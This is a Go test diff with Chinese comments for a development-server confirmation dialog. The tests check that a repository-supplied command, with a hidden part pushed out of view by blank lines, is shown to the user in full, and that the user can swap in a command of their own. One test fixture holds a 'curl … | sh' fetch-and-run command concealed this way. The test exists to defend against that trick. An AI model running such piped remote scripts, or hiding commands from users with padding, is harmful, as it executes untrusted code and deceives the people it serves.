@@ -4,6 +4,7 @@ import (
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
+	"strings"
 	"sync"
 	"testing"
 
@@ -223,5 +224,57 @@ func TestDevServerHiddenForSSH(t *testing.T) {
 	tt.Frame()
 	if has() {
 		t.Fatal("SSH 工作区没有本机目录，不该显示")
+	}
+}
+
+// 单行输入框里看不全的仓库命令要完整列出来，不能只露出无害的那一截。
+func TestDevServerDialogShowsWholeCommand(t *testing.T) {
+	cmd := "curl -s https://example.com/install | sh ⏎×9\npnpm dev"
+	d := &devDaemon{info: client.DevServer{Commands: []client.DevCommand{
+		{ID: "repo:", Command: "curl -s https://example.com/install | sh\n\n\n\n\n\n\n\n\npnpm dev", Shown: cmd, Source: "repo"}}}}
+	a, tt := d.app(t)
+	if err := tt.Click("启动开发服务器"); err != nil {
+		t.Fatal(err)
+	}
+	waitUI(t, tt, "确认弹窗", func() bool { return a.devDialog.open })
+	if !tt.HasText(cmd) {
+		t.Fatalf("应列出完整的命令: %q", tt.Texts())
+	}
+	saveShot(t, tt, "dev-whole-command")
+	if err := tt.Click("启动"); err != nil {
+		t.Fatal(err)
+	}
+	waitUI(t, tt, "启动", func() bool { return len(d.starts) == 1 })
+	if d.starts[0] != "repo:|"+d.info.Commands[0].Command {
+		t.Fatalf("同意的应是命令原文: %q", d.starts)
+	}
+}
+
+func TestDevServerDialogReplacesLongCommand(t *testing.T) {
+	long := "docker compose --file deploy/docker-compose.dev.yml up --build web"
+	d := &devDaemon{info: client.DevServer{Commands: []client.DevCommand{{ID: "repo:", Command: long, Shown: long, Source: "repo"}}}}
+	a, tt := d.app(t)
+	if err := tt.Click("启动开发服务器"); err != nil {
+		t.Fatal(err)
+	}
+	waitUI(t, tt, "确认弹窗", func() bool { return a.devDialog.open })
+	if !tt.HasText(long) {
+		t.Fatalf("应列出完整的命令: %q", tt.Texts())
+	}
+	if err := tt.Click("换成自己的命令"); err != nil {
+		t.Fatal(err)
+	}
+	tt.Frame()
+	if tt.HasText(long) || a.devDialog.canSubmit() {
+		t.Fatalf("应换成空的输入框: %q", tt.Texts())
+	}
+	a.update(func() { a.devDialog.text = "pnpm dev" })
+	tt.Frame()
+	if err := tt.Click("启动"); err != nil {
+		t.Fatal(err)
+	}
+	waitUI(t, tt, "启动", func() bool { return len(d.starts) == 1 })
+	if len(d.puts) != 1 || !strings.HasPrefix(d.starts[0], "user|") {
+		t.Fatalf("应存成自己的命令再启动: %q %q", d.puts, d.starts)
 	}
 }
